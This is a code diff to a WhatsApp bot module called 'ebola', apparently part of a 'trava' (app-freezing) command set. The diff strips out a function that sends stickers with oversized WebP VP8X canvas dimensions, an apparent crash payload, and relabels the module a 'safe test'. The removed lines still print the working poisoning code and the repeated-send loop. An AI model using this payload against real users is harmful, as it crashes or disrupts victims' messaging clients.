@@ -16,44 +16,18 @@ function carregar() {
   return buffer;
 }
 
-function envenenar(origem, dim) {
-  const b = Buffer.from(origem);
-  const d = Math.min(dim, 16777216) - 1;
-  const vp8x = b.indexOf("VP8X");
-
-  if (vp8x >= 0) {
-    b.writeUIntLE(d, vp8x + 12, 3);
-    b.writeUIntLE(d, vp8x + 15, 3);
-    return b;
-  }
-
-  const chunk = Buffer.alloc(18);
-  chunk.write("VP8X", 0);
-  chunk.writeUInt32LE(10, 4);
-  chunk[8] = 0x10;
-  chunk.writeUIntLE(d, 12, 3);
-  chunk.writeUIntLE(d, 15, 3);
-
-  const saida = Buffer.concat([b.subarray(0, 12), chunk, b.subarray(12)]);
-  saida.writeUInt32LE(saida.length - 8, 4);
-  return saida;
-}
-
 const mod = {
   slug: "ebola",
   nome: "ebola",
   async run(sock, jid, opts = {}) {
     const { prepareWAMessageMedia } = await import("baileys");
-    const dim = numero(opts, "dim", 16384);
-    const rep = Math.min(numero(opts, "rep", 3), 15);
-    const payload = envenenar(carregar(), dim);
-
-    let up;
-    try {
-      up = await prepareWAMessageMedia({ sticker: payload }, { upload: sock.waUploadToServer });
-    } catch {
-      up = await prepareWAMessageMedia({ sticker: carregar() }, { upload: sock.waUploadToServer });
-    }
+    const dim = Math.min(numero(opts, "dim", 128), 512);
+    const rep = Math.min(numero(opts, "rep", 1), 3);
+    const payload = carregar();
+    const up = await prepareWAMessageMedia(
+      { sticker: payload },
+      { upload: sock.waUploadToServer }
+    );
 
     for (let i = 0; i < rep; i++) {
       await sock.relayMessage(
@@ -79,7 +53,7 @@ const mod = {
 
 export default {
   name: "ebola",
-  description: "Sticker com canvas WebP envenenado, em série.",
+  description: "Teste seguro de envio serializado de sticker.",
   commands: ["ebola", "trava-ebola"],
   usage: `${PREFIX}trava ebola --rep 3`,
   handle: (ctx) => executarTrava(ctx, mod),
